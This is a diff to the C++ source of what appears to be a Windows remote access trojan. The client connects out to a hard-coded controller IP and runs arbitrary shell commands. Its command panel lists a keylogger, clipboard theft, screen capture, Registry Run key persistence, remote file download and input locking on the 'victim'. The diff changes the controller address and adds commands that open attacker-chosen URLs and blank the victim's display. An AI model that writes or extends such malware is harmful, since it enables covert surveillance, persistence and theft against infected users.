@@ -14,6 +14,7 @@
 #include <iomanip>
 #include <mmsystem.h>
 #include <tlhelp32.h>
+#include <shellapi.h>
 
 #pragma comment(lib, "Shell32.lib")
 #pragma comment(lib, "ws2_32.lib")
@@ -42,7 +43,7 @@ int main() {
     sockaddr_in serverAddr;
     serverAddr.sin_family = AF_INET;
     serverAddr.sin_port = htons(5555);
-    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.13");
+    serverAddr.sin_addr.s_addr = inet_addr("192.168.7.14");
 
     if (connect(sock, (sockaddr*)&serverAddr, sizeof(serverAddr)) != 0) {
         return 1;
@@ -83,7 +84,7 @@ int main() {
     addRow("popup <msg>", "Spawn a MessageBox on victim");
     addRow("popflood <msg> <count>", "Flood the screen with popups");
     addRow("download <url> <path>", "Download a remote file to disk");
-    addRow("screenshot [path]", "Capture victim screen as BMP");
+    addRow("screenshot <path>", "Capture victim screen as BMP");
     addRow("getclipboard", "Get current clipboard of target user");
     addRow("kill <pid>", "Kill process on target by PID");
     addRow("rg_persist", "Add Registry Run key persistence");
@@ -95,6 +96,8 @@ int main() {
     addRow("lockkeys <sec>", "lock all user's key input for x sec");
     addRow("proc", "list all current running processes with their owners");
     addRow("keylogger <sec>", "log and list all user input done in x seconds");
+    addRow("openurl <url>", "launch a custom url on user's default browser");
+    addRow("monitoroff", "turn user's screen blank until user input");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -944,6 +947,34 @@ int main() {
             continue; 
         }
 
+        if (cleanCommand.rfind("openurl", 0) == 0) {
+            string url = cleanCommand.substr(8);
+            string prompt = returnPrompt();
+            string eMsg = "[+] successfully launched user's browser url: " + url + "\r\n";
+
+            HINSTANCE cast = ShellExecuteA(NULL, "open", url.c_str(), NULL, NULL, SW_SHOWNORMAL);
+            if (reinterpret_cast<INT_PTR>(cast) <= 32) {
+                eMsg = "[-] failed to launch user's browser on url: " + url + "\r\n";
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue; 
+            }
+
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue; 
+        }
+
+        if (cleanCommand == "monitoroff") {
+            SendMessage(HWND_BROADCAST, WM_SYSCOMMAND, SC_MONITORPOWER, 2);
+            string prompt = returnPrompt();
+            string eMsg = "[+] user's display is now off\r\n";
+
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -1054,7 +1085,7 @@ string returnCommandPannel() {
     addRow("popup <msg>", "Spawn a MessageBox on victim");
     addRow("popflood <msg> <count>", "Flood the screen with popups");
     addRow("download <url> <path>", "Download a remote file to disk");
-    addRow("screenshot [path]", "Capture victim screen as BMP");
+    addRow("screenshot <path>", "Capture victim screen as BMP");
     addRow("getclipboard", "Get current clipboard of target user");
     addRow("kill <pid>", "Kill process on target by PID");
     addRow("rg_persist", "Add Registry Run key persistence");
@@ -1066,6 +1097,8 @@ string returnCommandPannel() {
     addRow("lockkeys <sec>", "lock all user's key input for x sec");
     addRow("proc", "list all current running processes with their owners");
     addRow("keylogger <sec>", "log and list all user input done in x seconds");
+    addRow("openurl <url>", "launch a custom url on user's default browser");
+    addRow("monitoroff", "turn user's screen blank until user input");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
